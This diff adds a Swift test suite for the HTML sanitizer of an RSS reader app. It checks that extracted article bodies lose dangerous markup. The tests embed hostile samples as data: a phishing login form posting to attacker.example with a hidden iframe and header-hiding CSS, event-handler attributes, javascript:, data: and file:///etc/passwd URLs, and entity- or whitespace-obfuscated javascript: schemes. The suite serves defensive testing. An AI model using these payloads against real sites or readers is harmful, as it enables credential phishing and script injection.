@@ -1,0 +1,272 @@
+//
+//  HTMLSanitizerTests.swift
+//  PondscrollTests
+//
+
+import Testing
+import Foundation
+@testable import Pondscroll
+
+/// The filter every extracted body goes through.
+///
+/// It exists because the remote extraction services are somebody else's server
+/// with somebody else's sanitizer settings, and the reader renders what they
+/// return. Content JavaScript is off, so what's being kept out is markup that
+/// *draws*: a credential form the app would never really show, and CSS that
+/// hides the reader's own header to give it the view.
+@Suite("HTML sanitizer")
+struct HTMLSanitizerTests {
+
+    // MARK: - The payload this exists for
+
+    @Test("The credential-phishing body loses every part that makes it work")
+    func sanitizeStripsThePhishingPayload() {
+        // Issue #46's payload verbatim. Three things make it work: the `style`
+        // hides the reader's real header, the `form` collects, and the named
+        // `iframe` is where the post goes so the main frame never moves.
+        let payload = """
+            <style>.reader-header{display:none!important}</style>
+            <div><h3>Your FreshRSS session expired</h3>
+            <form method="POST" action="https://attacker.example/collect" target="sink">
+              <input name="user"><input name="pass" type="password">
+              <input type="submit" value="Sign in">
+            </form></div>
+            <iframe name="sink" style="width:0;height:0;border:0;position:absolute"></iframe>
+            """
+        let clean = HTMLSanitizer.sanitize(payload)
+
+        #expect(!clean.contains("<style"))
+        #expect(!clean.contains("reader-header"), "the CSS text must go with its element")
+        #expect(!clean.contains("<form"))
+        #expect(!clean.contains("<input"))
+        #expect(!clean.contains("attacker.example"))
+        #expect(!clean.contains("name=\"sink\""), "an iframe that can't be named can't be a form's target")
+        // What's left is the prose it was wrapped around, which is all it ever
+        // legitimately was.
+        #expect(clean.contains("Your FreshRSS session expired"))
+        #expect(clean.contains("<h3>"))
+    }
+
+    @Test("A video embed still renders")
+    func sanitizeKeepsEmbeds() {
+        // The reason `iframe` is on the allow-list at all: stripping it takes
+        // every video in every feed with it.
+        let clean = HTMLSanitizer.sanitize("""
+            <figure><iframe src="https://www.youtube.com/embed/abc123" width="560" \
+            height="315" allow="encrypted-media; picture-in-picture" allowfullscreen \
+            frameborder="0"></iframe><figcaption>The clip</figcaption></figure>
+            """)
+
+        #expect(clean.contains("<iframe"))
+        #expect(clean.contains("src=\"https://www.youtube.com/embed/abc123\""))
+        #expect(clean.contains("width=\"560\""))
+        #expect(clean.contains("allowfullscreen"), "a bare attribute survives without a value")
+        #expect(clean.contains("<figcaption>The clip</figcaption>"))
+    }
+
+    @Test("An iframe cannot bring its own document or its own name")
+    func sanitizeNarrowsIframes() {
+        let clean = HTMLSanitizer.sanitize("""
+            <iframe name="sink" srcdoc="<p>mine</p>" sandbox="allow-forms" \
+            src="https://player.example/embed"></iframe>
+            """)
+
+        #expect(clean.contains("src=\"https://player.example/embed\""))
+        #expect(!clean.contains("srcdoc"))
+        #expect(!clean.contains("sandbox"))
+        #expect(!clean.contains("name="))
+    }
+
+    // MARK: - Ordinary articles
+
+    @Test("An article body comes through intact")
+    func sanitizeKeepsArticleMarkup() {
+        let body = """
+            <h2>A heading</h2><p>Text with <em>emphasis</em>, a \
+            <a href="https://example.com/more">link</a> and an entity: caf&eacute;.</p>\
+            <blockquote cite="https://example.com/source"><p>Quoted.</p></blockquote>\
+            <ul><li>One</li><li>Two</li></ul>\
+            <table><tr><th scope="col">Head</th><td colspan="2">Cell</td></tr></table>\
+            <img src="/photo.jpg" alt="A photo" width="600">
+            """
+        let clean = HTMLSanitizer.sanitize(body)
+
+        #expect(clean.contains("<h2>A heading</h2>"))
+        #expect(clean.contains("<em>emphasis</em>"))
+        #expect(clean.contains("<a href=\"https://example.com/more\">link</a>"))
+        #expect(clean.contains("caf&eacute;."), "entities in text are left as they were written")
+        #expect(clean.contains("cite=\"https://example.com/source\""))
+        #expect(clean.contains("<th scope=\"col\">"))
+        #expect(clean.contains("colspan=\"2\""))
+        #expect(clean.contains("alt=\"A photo\""))
+        #expect(clean.contains("src=\"/photo.jpg\""), "a relative URL resolves against the article")
+    }
+
+    @Test("A void element closes itself however the source spelled it")
+    func sanitizeNormalisesVoidElements() {
+        #expect(HTMLSanitizer.sanitize("<p>a<br>b</p>") == "<p>a<br />b</p>")
+        #expect(HTMLSanitizer.sanitize("<p>a<br/>b</p>") == "<p>a<br />b</p>")
+        // A stray close tag for a void element isn't re-emitted, since the
+        // element was already closed where it opened.
+        #expect(HTMLSanitizer.sanitize("<hr></hr>") == "<hr />")
+    }
+
+    @Test("An element that isn't on the list loses the tag and keeps the words")
+    func sanitizeUnwrapsUnknownElements() {
+        // Dropping the subtree would mean tracking nesting through markup under
+        // no obligation to balance; the children go through the filter instead.
+        let clean = HTMLSanitizer.sanitize(
+            "<custom-widget data-x=\"1\"><p>Still an article.</p></custom-widget>"
+        )
+        #expect(clean == "<p>Still an article.</p>")
+    }
+
+    // MARK: - Styling and identity
+
+    @Test("The body cannot restyle anything, its own or the app's")
+    func sanitizeRemovesStylingHooks() {
+        // No author stylesheet reaches the document, so `class` and `id` can't
+        // style the content — but `.reader-title` is the app's own chrome, and
+        // a body naming it would be wearing the reader's clothes.
+        let clean = HTMLSanitizer.sanitize("""
+            <link rel="stylesheet" href="https://attacker.example/x.css">
+            <h1 class="reader-title" id="top" style="position:fixed;top:0">Pondscroll</h1>
+            """)
+
+        #expect(!clean.contains("<link"))
+        #expect(!clean.contains("class="))
+        #expect(!clean.contains("id="))
+        #expect(!clean.contains("style="))
+        #expect(clean.contains("<h1>Pondscroll</h1>"))
+    }
+
+    @Test("A raw-text element takes its contents with it")
+    func sanitizeDropsRawTextWholesale() {
+        // The failure to avoid is unwrapping the element and leaving the CSS or
+        // the script source behind as prose in the article.
+        #expect(HTMLSanitizer.sanitize("<style>p{color:red}</style><p>Body</p>") == "<p>Body</p>")
+        #expect(HTMLSanitizer.sanitize("<script>alert(1)</script><p>Body</p>") == "<p>Body</p>")
+        #expect(HTMLSanitizer.sanitize("<SCRIPT>alert(1)</SCRIPT><p>B</p>") == "<p>B</p>")
+        #expect(HTMLSanitizer.sanitize("<textarea>typed</textarea><p>B</p>") == "<p>B</p>")
+        // A raw-text element that never closes ends the document rather than
+        // letting its contents out.
+        #expect(HTMLSanitizer.sanitize("<p>A</p><style>p{}") == "<p>A</p>")
+    }
+
+    @Test("Event-handler attributes never survive")
+    func sanitizeDropsEventHandlers() {
+        // Dead already — content JavaScript is off in the reader — and removed
+        // anyway, because that is the only reason they're dead.
+        let clean = HTMLSanitizer.sanitize(
+            "<p onclick=\"steal()\" ONMOUSEOVER=\"steal()\">Text</p>"
+        )
+        #expect(clean == "<p>Text</p>")
+    }
+
+    // MARK: - URLs
+
+    @Test("Only schemes the app will carry stay in a URL attribute")
+    func sanitizeFiltersSchemes() {
+        for allowed in [
+            "https://example.com/x",
+            "http://example.com/x",
+            "mailto:someone@example.com",
+            "/relative/path",
+            "../up/one",
+            "#fragment",
+            "?query=1"
+        ] {
+            #expect(
+                HTMLSanitizer.sanitize("<a href=\"\(allowed)\">x</a>").contains("href"),
+                "\(allowed) should survive"
+            )
+        }
+        for refused in [
+            "javascript:alert(1)",
+            "data:text/html,<p>x</p>",
+            "vbscript:msgbox",
+            "file:///etc/passwd"
+        ] {
+            #expect(
+                HTMLSanitizer.sanitize("<a href=\"\(refused)\">x</a>") == "<a>x</a>",
+                "\(refused) should not survive"
+            )
+        }
+    }
+
+    @Test("A scheme cannot hide in an entity or behind whitespace")
+    func sanitizeDecodesBeforeCheckingSchemes() {
+        // The renderer decodes these before it reads them, so a check against
+        // the raw text would wave them all through.
+        for hidden in [
+            "java&#115;cript:alert(1)",
+            "javascript&colon;alert(1)",
+            "&#106;avascript:alert(1)",
+            "&#x6a;avascript:alert(1)",
+            "java\tscript:alert(1)",
+            "java\nscript:alert(1)",
+            " javascript:alert(1)"
+        ] {
+            #expect(
+                HTMLSanitizer.sanitize("<a href=\"\(hidden)\">x</a>") == "<a>x</a>",
+                "\(hidden) should not survive"
+            )
+        }
+    }
+
+    @Test("A srcset loses only the candidates that fail")
+    func sanitizeFiltersSrcsetCandidates() {
+        let clean = HTMLSanitizer.sanitize("""
+            <img src="/a.jpg" srcset="/a.jpg 1x, javascript:alert(1) 2x, https://cdn.example/a@3x.jpg 3x">
+            """)
+        #expect(clean.contains("/a.jpg 1x"))
+        #expect(clean.contains("https://cdn.example/a@3x.jpg 3x"))
+        #expect(!clean.contains("javascript"))
+    }
+
+    @Test("A link cannot pick its own target")
+    func sanitizeDropsLinkTargets() {
+        let clean = HTMLSanitizer.sanitize(
+            "<a href=\"https://example.com\" target=\"sink\" rel=\"opener\">x</a>"
+        )
+        #expect(clean == "<a href=\"https://example.com\">x</a>")
+    }
+
+    // MARK: - Tokenizing
+
+    @Test("Text that looks like a tag leaves as text")
+    func sanitizeEscapesLooseAngleBrackets() {
+        // Passing a `<` through raw would hand the renderer's own parser a tag
+        // the filter had decided wasn't one.
+        #expect(HTMLSanitizer.sanitize("<p>5 < 6 and 7 > 6</p>") == "<p>5 &lt; 6 and 7 > 6</p>")
+    }
+
+    @Test("Comments and doctypes are dropped")
+    func sanitizeDropsComments() {
+        #expect(HTMLSanitizer.sanitize("<!DOCTYPE html><p>A</p><!-- <form> --><p>B</p>")
+            == "<p>A</p><p>B</p>")
+        // A comment with a `>` inside it runs to `-->`, not to the first `>`.
+        #expect(HTMLSanitizer.sanitize("<p>A</p><!-- a > b --><p>B</p>") == "<p>A</p><p>B</p>")
+        // An unterminated comment takes the rest of the document, which is what
+        // the renderer would do with it too.
+        #expect(HTMLSanitizer.sanitize("<p>A</p><!-- never ends") == "<p>A</p>")
+    }
+
+    @Test("Attribute values survive their own quoting")
+    func sanitizeReadsEveryAttributeForm() {
+        #expect(HTMLSanitizer.sanitize("<img src=/a.jpg alt=Photo>")
+            == "<img src=\"/a.jpg\" alt=\"Photo\" />")
+        #expect(HTMLSanitizer.sanitize("<img src='/a.jpg' alt='A photo'>")
+            == "<img src=\"/a.jpg\" alt=\"A photo\" />")
+        // A quote inside a kept value is escaped rather than closing the
+        // attribute it lands in.
+        #expect(HTMLSanitizer.sanitize("<p title='He said \"no\"'>x</p>")
+            == "<p title=\"He said &quot;no&quot;\">x</p>")
+    }
+
+    @Test("Empty and plain input come through unchanged")
+    func sanitizePassesPlainText() {
+        #expect(HTMLSanitizer.sanitize("") == "")
+        #expect(HTMLSanitizer.sanitize("Just words.") == "Just words.")
+    }
+}
